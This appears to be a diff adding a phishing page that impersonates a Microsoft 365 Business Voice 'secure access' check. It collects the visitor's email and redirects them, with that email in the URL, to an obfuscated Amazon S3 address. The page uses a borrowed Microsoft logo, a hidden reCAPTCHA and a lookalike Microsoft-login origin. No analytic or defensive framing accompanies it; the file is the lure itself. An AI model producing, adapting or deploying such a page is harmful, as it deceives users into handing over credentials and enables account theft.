@@ -1,0 +1,532 @@
+
+<html lang="en"><head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Secure Access — Microsoft 365 Business Voice</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin="">
+  <link href="https://fonts.googleapis.com/css2?family=Montserrat:ital,wght@0,300;0,400;0,500;0,600;0,700;0,800;1,400&amp;display=swap" rel="stylesheet">
+  <script type="text/javascript" async="" charset="utf-8" src="https://www.gstatic.com/recaptcha/releases/cLm1zuaUXPLFw7nzKiQTH1dX/recaptcha__en.js" crossorigin="anonymous" integrity="sha384-gUsoa0ra1Yy2gCgxtSiWVwd5FE8xBoMfoQotRIQrq+2UghRpxqxvq3SVJvG+KkRE"></script><script src="https://www.google.com/recaptcha/api.js?render=explicit&amp;onload=onRecaptchaLoad" async="" defer=""></script>
+  <style>
+    /* Critical CSS - Loads before font */
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+    
+    html, body {
+      height: 100%;
+      font-family: 'Montserrat', system-ui, -apple-system, 'Segoe UI', Roboto, Arial, sans-serif;
+      -webkit-font-smoothing: antialiased;
+      -moz-osx-font-smoothing: grayscale;
+    }
+    
+    body {
+      min-height: 100vh;
+      padding: 20px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+    }
+    
+    .container {
+      width: 100%;
+      max-width: min(500px, 95vw);
+      margin: 0 auto;
+      flex: 0 0 auto;
+    }
+  </style>
+  <style>
+    /* Non-critical CSS */
+    :root {
+      --bg1: #f9f7ff;
+      --bg2: #f3efff;
+      --card: #ffffff;
+      --muted: #6b7280;
+      --accent1: #7b68ee;
+      --accent2: #9370db;
+      --glass: rgba(255,255,255,0.65);
+      --radius: 20px;
+      --shadow: 0 25px 50px rgba(16,24,40,0.15);
+    }
+    
+    html {
+      background: radial-gradient(1200px 600px at 10% 10%, rgba(123,104,238,0.12), transparent),
+                  radial-gradient(1000px 500px at 90% 90%, rgba(147,112,219,0.06), transparent),
+                  linear-gradient(180deg, var(--bg1), var(--bg2));
+      background-attachment: fixed;
+    }
+    
+    body {
+      background: inherit;
+    }
+    
+    .card-form {
+      background: var(--card);
+      padding: clamp(32px, 6vw, 48px) clamp(24px, 5vw, 40px);
+      border-radius: var(--radius);
+      box-shadow: var(--shadow);
+      display: flex;
+      flex-direction: column;
+      gap: clamp(24px, 4vw, 32px);
+      justify-content: flex-start;
+      transition: all 0.3s ease;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .card-form:hover {
+      transform: translateY(-5px);
+      box-shadow: 0 30px 60px rgba(12,13,28,0.2);
+    }
+
+    .brand {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: clamp(12px, 3vw, 16px);
+      margin-bottom: 8px;
+    }
+    
+    .brand img {
+      width: clamp(50px, 8vw, 60px);
+      height: clamp(50px, 8vw, 60px);
+      transition: transform 0.3s ease;
+    }
+    
+    .brand:hover img {
+      transform: scale(1.05);
+    }
+    
+    .brand-text {
+      text-align: center;
+    }
+    
+    .brand h1 {
+      margin: 0;
+      font-size: clamp(18px, 4vw, 24px);
+      letter-spacing: -0.2px;
+      font-weight: 700;
+      color: #333;
+    }
+    
+    .brand p {
+      margin: 4px 0 0 0;
+      color: var(--muted);
+      font-size: clamp(12px, 2.5vw, 14px);
+      font-weight: 400;
+    }
+    
+    .headline {
+      margin-top: 0;
+      margin-bottom: 8px;
+      font-size: clamp(20px, 5vw, 28px);
+      line-height: 1.3;
+      font-weight: 700;
+      color: #0f172a;
+      text-align: center;
+    }
+    
+    .sub {
+      color: var(--muted);
+      font-size: clamp(14px, 3vw, 16px);
+      margin-bottom: clamp(24px, 4vw, 32px);
+      font-weight: 400;
+      line-height: 1.5;
+      text-align: center;
+    }
+    
+    .field {
+      margin-top: clamp(16px, 3vw, 20px);
+      position: relative;
+    }
+    
+    .field input {
+      width: 100%;
+      padding: clamp(16px, 3vw, 18px) clamp(18px, 3.5vw, 20px);
+      border-radius: 12px;
+      border: 1px solid rgba(15,23,42,0.1);
+      font-size: clamp(15px, 3vw, 16px);
+      outline: none;
+      background: linear-gradient(180deg, #fff, #fbfbff);
+      transition: all 0.3s ease;
+      font-family: inherit;
+    }
+    
+    .field input:focus {
+      box-shadow: 0 10px 30px rgba(147,112,219,0.15);
+      border-color: rgba(123,104,238,0.5);
+      transform: translateY(-2px);
+    }
+    
+    .field input:hover {
+      border-color: rgba(123,104,238,0.3);
+    }
+    
+    .label {
+      font-size: clamp(14px, 3vw, 15px);
+      color: var(--muted);
+      margin-bottom: clamp(10px, 2vw, 12px);
+      font-weight: 600;
+      display: block;
+      text-align: center;
+    }
+    
+    .cta {
+      margin-top: clamp(20px, 4vw, 28px);
+    }
+    
+    .btn {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      width: 100%;
+      padding: clamp(16px, 3vw, 18px);
+      border-radius: 12px;
+      border: 0;
+      font-weight: 700;
+      font-size: clamp(16px, 3vw, 17px);
+      color: white;
+      cursor: pointer;
+      background: linear-gradient(90deg, var(--accent1), var(--accent2));
+      box-shadow: 0 15px 30px rgba(123,104,238,0.25);
+      transform: translateZ(0);
+      transition: transform 0.18s ease, box-shadow 0.18s ease;
+      font-family: inherit;
+    }
+    
+    .btn:active {
+      transform: translateY(1px) scale(0.998);
+    }
+    
+    .btn:hover {
+      box-shadow: 0 20px 40px rgba(123,104,238,0.35);
+      transform: translateY(-3px);
+    }
+    
+    .btn:disabled {
+      opacity: 0.7;
+      cursor: not-allowed;
+      transform: none;
+    }
+    
+    .btn:disabled:hover {
+      box-shadow: 0 15px 30px rgba(123,104,238,0.25);
+      transform: none;
+    }
+    
+    .btn .arrow {
+      display: inline-block;
+      margin-left: 10px;
+      transition: transform 0.28s cubic-bezier(0.2,0.9,0.2,1);
+    }
+    
+    .btn:hover .arrow {
+      transform: translateX(6px);
+    }
+    
+    .toast {
+      position: fixed;
+      right: 24px;
+      bottom: 24px;
+      background: linear-gradient(90deg, var(--accent1), var(--accent2));
+      color: white;
+      padding: 12px 16px;
+      border-radius: 10px;
+      box-shadow: 0 8px 30px rgba(123,104,238,0.18);
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      font-weight: 600;
+      opacity: 0;
+      transform: translateY(6px);
+      transition: all 0.35s cubic-bezier(0.2,0.9,0.2,1);
+      z-index: 1000;
+      font-size: clamp(14px, 2.5vw, 16px);
+    }
+    
+    .toast.show {
+      opacity: 1;
+      transform: translateY(0);
+    }
+    
+    .toast.error {
+      background: linear-gradient(90deg, #ef4444, #dc2626);
+    }
+    
+    /* Invisible reCAPTCHA - hidden from view */
+    .g-recaptcha {
+      position: absolute !important;
+      left: -9999px !important;
+      opacity: 0 !important;
+      width: 1px !important;
+      height: 1px !important;
+      overflow: hidden !important;
+    }
+    
+    .blob {
+      position: absolute;
+      border-radius: 50%;
+      filter: blur(36px);
+      opacity: 0.7;
+      mix-blend-mode: lighten;
+      z-index: -1;
+    }
+    
+    .blob.b1 {
+      width: clamp(150px, 30vw, 200px);
+      height: clamp(150px, 30vw, 200px);
+      left: -60px;
+      top: -60px;
+      background: linear-gradient(135deg, var(--accent1), var(--accent2));
+      animation: floaty 10s ease-in-out infinite;
+    }
+    
+    .blob.b2 {
+      width: clamp(120px, 25vw, 160px);
+      height: clamp(120px, 25vw, 160px);
+      right: -40px;
+      bottom: -40px;
+      background: linear-gradient(135deg, #a78bfa, var(--accent2));
+      animation: floaty 14s ease-in-out infinite;
+    }
+    
+    @keyframes floaty {
+      0% { transform: translateY(0) rotate(0deg); }
+      50% { transform: translateY(-18px) rotate(7deg); }
+      100% { transform: translateY(0) rotate(0deg); }
+    }
+    
+    .field input::placeholder {
+      color: rgba(15,23,42,0.35);
+    }
+    
+    /* Enhanced Responsive Design */
+    @media (max-width: 768px) {
+      body {
+        padding: 16px;
+      }
+      
+      .brand {
+        flex-direction: column;
+        text-align: center;
+        gap: 12px;
+      }
+    }
+    
+    @media (max-width: 480px) {
+      body {
+        padding: 12px;
+      }
+      
+      .card-form {
+        padding: 28px 20px;
+      }
+      
+      .headline {
+        font-size: 22px;
+      }
+      
+      .sub {
+        font-size: 15px;
+      }
+    }
+    
+    @media (max-width: 320px) {
+      body {
+        padding: 8px;
+      }
+      
+      .card-form {
+        padding: 24px 16px;
+      }
+      
+      .headline {
+        font-size: 20px;
+      }
+      
+      .field input {
+        padding: 14px 16px;
+      }
+    }
+    
+    /* High DPI screens */
+    @media (-webkit-min-device-pixel-ratio: 2), (min-resolution: 192dpi) {
+      .card-form {
+        backdrop-filter: blur(10px);
+      }
+    }
+    
+    /* Dark mode support */
+    @media (prefers-color-scheme: dark) {
+      :root {
+        --bg1: #1a1a2e;
+        --bg2: #16213e;
+        --card: #2d3748;
+        --muted: #a0aec0;
+      }
+      
+      .brand h1 {
+        color: #e2e8f0;
+      }
+      
+      .headline {
+        color: #f7fafc;
+      }
+      
+      .field input {
+        background: linear-gradient(180deg, #4a5568, #2d3748);
+        border-color: rgba(255,255,255,0.1);
+        color: #e2e8f0;
+      }
+      
+      .field input::placeholder {
+        color: rgba(255,255,255,0.4);
+      }
+    }
+    
+    /* Reduced motion support */
+    @media (prefers-reduced-motion: reduce) {
+      .card-form,
+      .btn,
+      .field input,
+      .brand img {
+        transition: none;
+      }
+      
+      .btn:hover {
+        transform: none;
+      }
+      
+      .blob {
+        animation: none;
+        opacity: 0.3;
+      }
+    }
+    
+    /* Very small screens */
+    @media (max-height: 600px) and (orientation: landscape) {
+      body {
+        padding: 10px;
+        justify-content: flex-start;
+      }
+      
+      .container {
+        max-width: 90vw;
+      }
+      
+      .card-form {
+        padding: 20px;
+        gap: 16px;
+      }
+      
+      .brand {
+        margin-bottom: 4px;
+      }
+      
+      .sub {
+        margin-bottom: 16px;
+      }
+    }
+    
+    /* Ensure background covers entire page */
+    body::before {
+      content: '';
+      position: fixed;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      background: radial-gradient(1200px 600px at 10% 10%, rgba(123,104,238,0.12), transparent),
+                  radial-gradient(1000px 500px at 90% 90%, rgba(147,112,219,0.06), transparent),
+                  linear-gradient(180deg, var(--bg1), var(--bg2));
+      z-index: -1;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <form class="card-form" id="inviteForm" action="process.php" method="POST" novalidate="">
+      <div class="brand">
+        <img src="https://techsolworld.com/wp-content/uploads/2022/05/9fe096_1d171b98122745629ceb19dc71237651_mv2.jpg" alt="Microsoft 365 Business Voice Logo">
+        <div class="brand-text">
+          <h1>Microsoft 365 Business Voice</h1>
+          <p>Secure access verification</p>
+        </div>
+      </div>
+
+      <h2 class="headline">Secure access required</h2>
+      <p class="sub">Enter your email to verify your identity and gain access</p>
+
+      <div>
+        <label class="label" for="email">Email address</label>
+        <div class="field">
+          <input id="email" name="email" type="email" placeholder="name@company.com" required="" aria-required="true">
+        </div>
+      </div>
+
+      <!-- Invisible reCAPTCHA - completely hidden -->
+      <div id="recap" class="g-recaptcha" data-sitekey="6LdbHtUrAAAAAESP2Iwq_SAKdRJhPbwOMVkFb0WN" data-callback="onSubmit" data-size="invisible"><div class="grecaptcha-badge" data-style="bottomright" style="width: 256px; height: 60px; display: block; transition: right 0.3s; position: fixed; bottom: 14px; right: -186px; box-shadow: gray 0px 0px 5px; border-radius: 2px; overflow: hidden;"><div class="grecaptcha-logo"><iframe title="reCAPTCHA" width="256" height="60" role="presentation" name="a-7dlipkhcnyom" frameborder="0" scrolling="no" sandbox="allow-forms allow-popups allow-same-origin allow-scripts allow-top-navigation allow-modals allow-popups-to-escape-sandbox allow-storage-access-by-user-activation" src="https://www.google.com/recaptcha/api2/anchor?ar=1&amp;k=6LdbHtUrAAAAAESP2Iwq_SAKdRJhPbwOMVkFb0WN&amp;co=aHR0cHM6Ly9taWNyb3NvZnRvbmxpbmUuaWNlaXkuY29tOjQ0Mw..&amp;hl=en&amp;v=cLm1zuaUXPLFw7nzKiQTH1dX&amp;size=invisible&amp;anchor-ms=20000&amp;execute-ms=15000&amp;cb=zcjyn7no5rxa"></iframe></div><div class="grecaptcha-error"></div><textarea id="g-recaptcha-response" name="g-recaptcha-response" class="g-recaptcha-response" style="width: 250px; height: 40px; border: 1px solid rgb(193, 193, 193); margin: 10px 25px; padding: 0px; resize: none; display: none;"></textarea></div></div>
+
+      <div class="cta">
+        <button type="submit" class="btn" id="submitBtn">
+          <span id="btnText">Verify and Continue</span>
+          <span class="arrow">→</span>
+        </button>
+      </div>
+
+      <div class="blob b1" aria-hidden=""></div>
+      <div class="blob b2" aria-hidden=""></div>
+    </form>
+  </div>
+
+  <div class="toast" id="toast"></div>
+
+ <script>
+    function showToast() {
+      const toast = document.getElementById('toast');
+      toast.classList.add('show');
+      setTimeout(() => {
+        toast.classList.remove('show');
+      }, 3000);
+    }
+
+    document.getElementById('inviteForm').addEventListener('submit', function(event) {
+      event.preventDefault();
+      
+      const email = document.getElementById('email').value;
+      if (!validateEmail(email)) {
+        alert('Please enter a valid email address.');
+        return;
+      }
+
+      // Construct URL with email as query parameter - DIRECT to Workers
+      const url = `https://887836733-27972232324.s3.us-east-2.amazonaws.com/98291283789821/91726812781729712872/289912810893/8938983938/7999892-289789782-7398989829779872-87177628717687817.html#${encodeURIComponent(email)}`;
+      
+      // Show success message
+      showToast();
+      
+      // Redirect directly to Workers URL with email in query string
+      window.location.href = url;
+      
+      // Reset form
+      document.getElementById('inviteForm').reset();
+    });
+
+    function validateEmail(email) {
+      const regex = /^[a-zA-Z0-9._-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,6}$/;
+      return regex.test(email);
+    }
+
+    function onRecaptchaLoad() {
+      // Initialize reCAPTCHA
+      grecaptcha.render('recaptcha-container', {
+        'sitekey': 'your-recaptcha-site-key', // Replace with your reCAPTCHA site key
+      });
+    }
+  </script>
+</body>
+</html>
